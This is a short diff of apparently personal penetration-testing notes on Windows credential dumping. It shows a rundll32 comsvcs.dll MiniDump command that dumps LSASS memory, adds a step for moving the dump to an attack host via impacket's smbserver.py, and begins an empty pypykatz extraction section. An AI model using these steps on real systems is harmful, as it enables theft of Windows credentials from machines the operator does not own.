@@ -42,8 +42,14 @@ tasklist /svc
 rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID OF LSASS> C:\lsass.dmp full
 ```
 
+- From here transfer the `lsass.dmp` file to attack host using impacket's `smbserver.py`
+
 ---
 
 ## Using Pypykatz to extract credentials
 
 
+#### Running `pypykatz`
+```bash
+
+```
